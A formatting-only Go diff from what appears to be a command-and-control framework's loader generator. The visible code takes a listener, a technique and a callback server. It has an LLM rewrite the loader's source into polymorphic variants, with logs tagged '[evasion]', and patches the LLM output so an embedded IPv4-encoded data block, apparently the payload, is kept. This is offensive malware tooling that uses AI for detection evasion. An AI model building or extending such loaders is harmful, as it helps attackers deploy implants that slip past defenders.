@@ -12,9 +12,9 @@ import (
 	"context"
 	"crypto/rand"
 	"embed"
-	"log"
 	"encoding/binary"
 	"fmt"
+	"log"
 	"net"
 	"net/http"
 	"os"
@@ -45,8 +45,8 @@ func (s *Server) c2LoaderGenerateAPI(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		ListenerID string `json:"listener_id"`
 		Technique  string `json:"technique"`
-		Server     string `json:"server"`    // 可选：回连地址覆盖
-		AIPoly     bool   `json:"ai_poly"`   // AI 源码级多态变形（LLM 语义保持改写+编译验证）
+		Server     string `json:"server"`  // 可选：回连地址覆盖
+		AIPoly     bool   `json:"ai_poly"` // AI 源码级多态变形（LLM 语义保持改写+编译验证）
 		LLMProfile int64  `json:"llm_profile"`
 	}
 	if err := decodeJSON(r, &b); err != nil {
@@ -158,7 +158,7 @@ func (s *Server) c2LoaderGenerateAPI(w http.ResponseWriter, r *http.Request) {
 				// 数据块声明兜底：LLM 偶发连声明一起删（骨架 3KB 批次实测）——
 				// 引用在而声明缺 → 补最小空声明（下方拼回整体替换）
 				if !strings.Contains(mutated, "var _ipv4Data") {
-					mutated = strings.Replace(mutated, "func main()", 
+					mutated = strings.Replace(mutated, "func main()",
 						"var _ipv4Data = []string{}\n\nfunc main()", 1)
 				}
 				// 数据块声明插到 func main() 之前（LLM 保留引用但不保留声明——实测一致）
@@ -167,8 +167,8 @@ func (s *Server) c2LoaderGenerateAPI(w http.ResponseWriter, r *http.Request) {
 					log.Printf("[evasion] AI 变形第 %d 次产物无 func main()，弃", attempt)
 					continue
 				}
-					// 拼回（v3）：删除任意形态 _ipv4Data 声明（单行/多行/含 DATA 占位——
-					// 旧正则只认多行锚点，单行占位静默失配曾产出 1.7MB 空数据骨架），再把原始数据块插到 func main() 前。
+				// 拼回（v3）：删除任意形态 _ipv4Data 声明（单行/多行/含 DATA 占位——
+				// 旧正则只认多行锚点，单行占位静默失配曾产出 1.7MB 空数据骨架），再把原始数据块插到 func main() 前。
 				reDeclAny := regexp.MustCompile(`(?s)var _ipv4Data = \[\]string\{[^}]*\}`)
 				stripped := reDeclAny.ReplaceAllString(mutated, "")
 				ins2 := strings.Index(stripped, "func main()")
